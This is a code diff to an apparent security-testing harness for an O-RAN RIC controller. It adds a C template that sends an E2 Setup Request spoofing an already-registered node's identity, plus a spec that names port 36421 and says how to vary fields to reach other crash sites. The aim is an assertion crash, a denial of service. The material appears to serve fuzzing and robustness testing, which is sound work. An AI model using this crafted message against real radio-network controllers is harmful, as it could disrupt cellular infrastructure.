@@ -523,6 +523,79 @@ static int send_forged_sub_response(void)
 }
 """,
 
+    "duplicate_e2_node": r"""
+/* Example: send E2 Setup Request with same global_e2_node_id as emu_agent.
+   The emu_agent already registered with PLMN=50501, ngran_gNB, NB_ID=1.
+   Sending a second E2 Setup from a new SCTP connection with the same
+   identity triggers assert in add_map_e2_node_sad (duplicate node). */
+#include "E2AP-PDU.h"
+#include "InitiatingMessage.h"
+#include "GlobalE2node-ID.h"
+#include "GlobalE2node-gNB-ID.h"
+#include "RANfunction-Item.h"
+
+static int send_duplicate_e2_setup(int fd)
+{
+    E2AP_PDU_t pdu;
+    memset(&pdu, 0, sizeof(pdu));
+    pdu.present = E2AP_PDU_PR_initiatingMessage;
+    pdu.choice.initiatingMessage = calloc(1, sizeof(InitiatingMessage_t));
+    InitiatingMessage_t *im = pdu.choice.initiatingMessage;
+    im->procedureCode = 1;  /* E2setup */
+    im->criticality = 0;
+    im->value.present = InitiatingMessage__value_PR_E2setupRequest;
+    E2setupRequest_t *req = &im->value.choice.E2setupRequest;
+
+    /* IE: TransactionID */
+    E2setupRequestIEs_t *ie1 = calloc(1, sizeof(*ie1));
+    ie1->id = 49;
+    ie1->criticality = 0;
+    ie1->value.present = E2setupRequestIEs__value_PR_TransactionID;
+    ie1->value.choice.TransactionID = 42;
+    ASN_SEQUENCE_ADD(&req->protocolIEs.list, ie1);
+
+    /* IE: GlobalE2node-ID — MUST match emu_agent's identity exactly */
+    E2setupRequestIEs_t *ie2 = calloc(1, sizeof(*ie2));
+    ie2->id = 20;
+    ie2->criticality = 0;
+    ie2->value.present = E2setupRequestIEs__value_PR_GlobalE2node_ID;
+    ie2->value.choice.GlobalE2node_ID.present = GlobalE2node_ID_PR_gNB;
+    GlobalE2node_gNB_ID_t *gnb = calloc(1, sizeof(*gnb));
+    /* PLMN = 505-01 → 05 f5 01 */
+    gnb->global_gNB_ID.plmn_id.buf = calloc(3, 1);
+    gnb->global_gNB_ID.plmn_id.size = 3;
+    gnb->global_gNB_ID.plmn_id.buf[0] = 0x05;
+    gnb->global_gNB_ID.plmn_id.buf[1] = 0xf5;
+    gnb->global_gNB_ID.plmn_id.buf[2] = 0x01;
+    /* NB_ID = 1 (28 bits) */
+    gnb->global_gNB_ID.gnb_id.present = GNB_ID_Choice_PR_gnb_ID;
+    gnb->global_gNB_ID.gnb_id.choice.gnb_ID.buf = calloc(4, 1);
+    gnb->global_gNB_ID.gnb_id.choice.gnb_ID.size = 4;
+    gnb->global_gNB_ID.gnb_id.choice.gnb_ID.bits_unused = 4;
+    gnb->global_gNB_ID.gnb_id.choice.gnb_ID.buf[3] = 0x10; /* 1 << 4 */
+    ie2->value.choice.GlobalE2node_ID.choice.gNB = gnb;
+    ASN_SEQUENCE_ADD(&req->protocolIEs.list, ie2);
+
+    /* IE: RANfunctions-List (one dummy entry with ranFunctionID) */
+    E2setupRequestIEs_t *ie3 = calloc(1, sizeof(*ie3));
+    ie3->id = 10;
+    ie3->criticality = 0;
+    ie3->value.present = E2setupRequestIEs__value_PR_RANfunctions_List;
+    RANfunction_ItemIEs_t *ri = calloc(1, sizeof(*ri));
+    ri->id = 8;
+    ri->criticality = 0;
+    ri->value.present = RANfunction_ItemIEs__value_PR_RANfunction_Item;
+    ri->value.choice.RANfunction_Item.ranFunctionID = 148;  /* KPM */
+    ri->value.choice.RANfunction_Item.ranFunctionRevision = 0;
+    ASN_SEQUENCE_ADD(&ie3->value.choice.RANfunctions_List.list, ri);
+    ASN_SEQUENCE_ADD(&req->protocolIEs.list, ie3);
+
+    int ret = send_pdu(&pdu);
+    ASN_STRUCT_FREE_CONTENTS_ONLY(asn_DEF_E2AP_PDU, &pdu);
+    return ret > 0 ? 0 : -1;
+}
+""",
+
     "absent_field": r"""
 /* Example: send truncated RICsubscriptionRequest after valid E2 Setup */
 /* Raw ASN.1 APER bytes: 1 IE instead of required 3.
@@ -582,6 +655,16 @@ ATTACK_SPECS: dict[str, str] = {
         "the ASSIGNED xapp_id but a fabricated ric_req_id that belongs to "
         "no active subscription. This exercises the ownership check path "
         "where the RIC looks up a subscription by ric_req_id."
+    ),
+    "duplicate_e2_node": (
+        "Open a NEW SCTP connection to port 36421 and send an E2 Setup Request "
+        "with the SAME GlobalE2node-ID as the emu_agent (PLMN=50501, ngran_gNB, "
+        "NB_ID=1). The emu_agent must already be connected. The RIC's Debug-build "
+        "assertion in add_map_e2_node_sad fires when it finds a duplicate node "
+        "identity in the E2 node table. Key: the GlobalE2node-ID fields (PLMN, "
+        "gNB type, NB_ID) must be byte-identical to the emu_agent's registration. "
+        "To hit a DIFFERENT crash site, vary the RANfunctions-List content or "
+        "the TransactionID while keeping the GlobalE2node-ID the same."
     ),
     "unchecked_reference": (
         "After E2 Setup, send a RIC_SUBSCRIPTION_RESPONSE (SuccessfulOutcome, "
